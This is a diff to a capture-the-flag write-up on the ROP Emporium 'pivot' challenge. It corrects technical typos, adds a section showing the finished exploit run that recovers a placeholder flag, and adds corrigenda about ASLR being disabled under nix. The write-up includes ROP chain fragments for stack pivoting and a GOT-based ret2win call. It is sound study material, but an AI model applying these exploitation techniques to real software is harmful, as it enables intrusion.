@@ -160,7 +160,7 @@ wrapper is:
 
 Consequently, in preparation for the `call`, the file descriptor goes into
 `rdi`, the buffer into `rsi`, and the size into `rdx`. The `mov    edi,0x0`
-informs us that the `fd` is 0, i.e. `stdout`. The `count` parameters are 256
+informs us that the `fd` is 0, i.e. `stdin`. The `count` parameters are 256
 (0x100) and 64 (0x40), respectively, matching what we learned from `strace`.
 
 ```sh
@@ -190,8 +190,11 @@ The gadgets within `usefulGadgets` are nice ones -- single instructions each
 followed by a `ret` -- that will let us:
 
 1. Place an arbitrary value into `rax`.
+
 2. Exchange the contents of `rsp` and `rax`.
+
 3. Load a QWORD that `rax` points to into `rax` itself.
+
 4. Add `rbp` to `rax`.
 
 Those first two, I suspect, are the mechanism for the stack pivot.
@@ -340,7 +343,7 @@ My intentions were off the mark. Since `uselessFunction` calls `exit` after
 before the ROP chain accomplishes its task. However, the hint makes it explicit
 that **we need to call `foothold_function`** to populate its `.got.plt` entry.
 
-### Offset to `ret2win`
+#### Offset to `ret2win`
 
 Running my old friend `objdump -M intel -d libpivot.so | less` and scrolling, I
 found that `foothold_function` is in the `.text` section of the shared object
@@ -393,7 +396,9 @@ and
 
 This should suffice, so I'll flesh out the ROP chain...
 
-The `TL/DR;` version looked like this:
+## Bringing it to Completion
+
+The `TL/DR;` version of `def rop_chain():` looked like this:
 
 ```python
     return (
@@ -401,7 +406,7 @@ The `TL/DR;` version looked like this:
         pop_rax + foothold_plt + call_rax +
         # Place .GOT.PLT address of foothold_function into RAX
         pop_rax + foothold_got +
-        # Place offset to ret2win into RBX and add it to RAX
+        # Place offset to ret2win into RBP and add it to RAX
         pop_rbp + offset_to_ret2win + add_rax_rbp +
         # Call ret2win
         call_rax
@@ -441,3 +446,67 @@ realized that my ROP chain left out this gadget entirely:
 ```python
     mov_rax_ptr = p64(0x4009c0)     # mov rax,QWORD PTR [rax]
 ```
+
+---
+
+After adding the critical gadget back in, I got the flag. My `exploit.py` was
+still pretty messy though, not something I would want an employer, client, or
+student to read.
+
+- I'll do some rudimentary linting and type checking, with no further comment.
+
+- Another sloppy thing that bothers me is that I hardcoded the leaked address
+*0x7ffff77fef10*. It worked, apparently, because it was unaffected by ASLR, but
+a better approach would be to fetch that address dynamically. PwnTools n00b that
+I am, I turned to YouTube and found an appropriate technique in
+[Pwntools Guide - Getting Started and Small Mistakes to avoid](https://www.youtube.com/watch?v=HUHeqqrx_iA) by Luke Perez at about 7:38.
+
+The final exploit in action:
+
+```sh
+$ python3 exploit.py
+[*] '/home/------/rop_emporium_all_challenges/07_pivot/pivot'
+    Arch:       amd64-64-little
+    RELRO:      Partial RELRO
+    Stack:      No canary found
+    NX:         NX enabled
+    PIE:        No PIE (0x400000)
+    RUNPATH:    b'.'
+    Stripped:   No
+[+] Starting local process './pivot': pid 19615
+[*] ROP Chain Length: 88
+[*] Pivot Chain Length: 64
+[*] Switching to interactive mode
+[*] Process './pivot' stopped with exit code 0 (pid 19615)
+Thank you!
+foothold_function(): Check out my .got.plt entry to gain a foothold into libpivot
+ROPE{a_placeholder_32byte_flag!}
+[*] Got EOF while reading in interactive
+$
+```
+
+### Corrigenda
+
+I don't cite LLMs for catching spelling errors in a writeup any more than I
+would credit *MS Word*'s built-in spellcheck when I wrote papers in college.
+However, when I fed `writeup.md` and `exploit.py` into Gemini for proofreading,
+it found two technical errors of mine that are worth acknowledging:
+
+1. The extra `ret` I added (line 22 of `exploit.py`) to fix the stack didn't
+work because the instruction was executed; rather, it worked because it filled
+the slot that `add rsp, 8` hopped over. Eight junk bytes would have had the
+same effect.
+
+2. ASLR should have had an effect on some high order bytes of the deliberately
+leaked address. Although I verified ASLR was on by checking that
+`/proc/sys/kernel/randomize_va_space` was 2, the `nix` environment turned it
+off:
+
+    ```sh
+    $ setarch --show
+    PER_LINUX (ADDR_NO_RANDOMIZE)
+    ```
+
+    Gemini provided a one-liner fix for `flake.nix`. After that I verified that
+    ASLR indeed changed the leaked address and my exploit still worked with
+    actual ASLR in place.
